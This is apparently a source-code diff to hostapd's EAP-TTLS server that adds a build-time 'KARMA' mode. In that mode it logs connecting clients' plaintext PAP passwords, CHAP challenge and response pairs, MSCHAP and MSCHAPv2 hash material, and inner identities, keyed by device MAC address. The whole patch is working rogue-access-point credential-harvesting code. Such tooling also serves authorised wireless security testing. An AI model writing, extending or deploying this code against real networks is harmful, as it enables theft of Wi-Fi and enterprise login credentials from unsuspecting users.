@@ -531,6 +531,24 @@ static void eap_ttls_process_phase2_pap(struct eap_sm *sm,
 					const u8 *user_password,
 					size_t user_password_len)
 {
+#ifdef CONFIG_KARMA
+	if (sm->cfg && user_password && user_password_len > 0) {
+		char user[256] = "", pass[256] = "";
+
+		if (sm->identity)
+			printf_encode(user, sizeof(user),
+				      sm->identity, sm->identity_len);
+		printf_encode(pass, sizeof(pass),
+			      user_password, user_password_len);
+		wpa_printf(MSG_INFO,
+			   "KARMA: TTLS/PAP plaintext password: user='%s'",
+			   user);
+		karma_log_eap_cred(sm,
+				   "sa=" MACSTR " identity=%s password=%s source=TTLS-PAP",
+				   MAC2STR(sm->peer_addr), user, pass);
+	}
+#endif /* CONFIG_KARMA */
+
 	if (!sm->user || !sm->user->password || sm->user->password_hash ||
 	    !(sm->user->ttls_auth & EAP_TTLS_AUTH_PAP)) {
 		wpa_printf(MSG_DEBUG, "EAP-TTLS/PAP: No plaintext user "
@@ -565,6 +583,32 @@ static void eap_ttls_process_phase2_chap(struct eap_sm *sm,
 	eap_ttls_state(data, FAILURE);
 #else /* CONFIG_FIPS */
 	u8 *chal, hash[CHAP_MD5_LEN];
+
+#ifdef CONFIG_KARMA
+	if (sm->cfg && challenge && password &&
+	    challenge_len == EAP_TTLS_CHAP_CHALLENGE_LEN &&
+	    password_len == 1 + EAP_TTLS_CHAP_PASSWORD_LEN) {
+		char user[256] = "";
+		char hex_challenge[EAP_TTLS_CHAP_CHALLENGE_LEN * 2 + 1];
+		char hex_response[EAP_TTLS_CHAP_PASSWORD_LEN * 2 + 1];
+
+		if (sm->identity)
+			printf_encode(user, sizeof(user),
+				      sm->identity, sm->identity_len);
+		wpa_snprintf_hex(hex_challenge, sizeof(hex_challenge),
+				 challenge, challenge_len);
+		wpa_snprintf_hex(hex_response, sizeof(hex_response),
+				 password + 1, EAP_TTLS_CHAP_PASSWORD_LEN);
+		wpa_printf(MSG_INFO,
+			   "KARMA: TTLS/CHAP: user='%s' chap_id=0x%02x",
+			   user, password[0]);
+		karma_log_eap_cred(sm,
+				   "sa=" MACSTR " identity=%s source=TTLS-CHAP "
+				   "chap_id=%02x challenge=%s response=%s",
+				   MAC2STR(sm->peer_addr), user, password[0],
+				   hex_challenge, hex_response);
+	}
+#endif /* CONFIG_KARMA */
 
 	if (challenge == NULL || password == NULL ||
 	    challenge_len != EAP_TTLS_CHAP_CHALLENGE_LEN ||
@@ -656,11 +700,11 @@ static void eap_ttls_process_phase2_mschap(struct eap_sm *sm,
 		return;
 	}
 
-#ifdef CONFIG_TESTING_OPTIONS
+#if defined(CONFIG_TESTING_OPTIONS) || defined(CONFIG_KARMA)
 	eap_server_mschap_rx_callback(sm, "TTLS-MSCHAP",
 				      sm->identity, sm->identity_len,
 				      challenge, response + 2 + 24);
-#endif /* CONFIG_TESTING_OPTIONS */
+#endif /* CONFIG_TESTING_OPTIONS || CONFIG_KARMA */
 
 	if (os_memcmp_const(challenge, chal, EAP_TTLS_MSCHAP_CHALLENGE_LEN)
 	    != 0 ||
@@ -788,7 +832,7 @@ static void eap_ttls_process_phase2_mschapv2(struct eap_sm *sm,
 	}
 
 	rx_resp = response + 2 + EAP_TTLS_MSCHAPV2_CHALLENGE_LEN + 8;
-#ifdef CONFIG_TESTING_OPTIONS
+#if defined(CONFIG_TESTING_OPTIONS) || defined(CONFIG_KARMA)
 	{
 		u8 challenge2[8];
 
@@ -799,7 +843,7 @@ static void eap_ttls_process_phase2_mschapv2(struct eap_sm *sm,
 						      challenge2, rx_resp);
 		}
 	}
-#endif /* CONFIG_TESTING_OPTIONS */
+#endif /* CONFIG_TESTING_OPTIONS || CONFIG_KARMA */
 	if (os_memcmp_const(nt_response, rx_resp, 24) == 0) {
 		wpa_printf(MSG_DEBUG, "EAP-TTLS/MSCHAPV2: Correct "
 			   "NT-Response");
@@ -1063,6 +1107,14 @@ static void eap_ttls_process_phase2(struct eap_sm *sm,
 				      parse.user_name,
 				      parse.user_name_len);
 			eap_log_msg(sm, "TTLS-User-Name '%s'", nbuf);
+#ifdef CONFIG_KARMA
+			wpa_printf(MSG_INFO,
+				   "KARMA: TTLS inner identity: '%s'", nbuf);
+			karma_log_eap_cred(sm,
+					   "sa=" MACSTR " ttls_identity=%s source=TTLS",
+					   MAC2STR(sm->peer_addr), nbuf);
+			karma_emit_eap_identity(sm, nbuf);
+#endif /* CONFIG_KARMA */
 			os_free(nbuf);
 		}
 
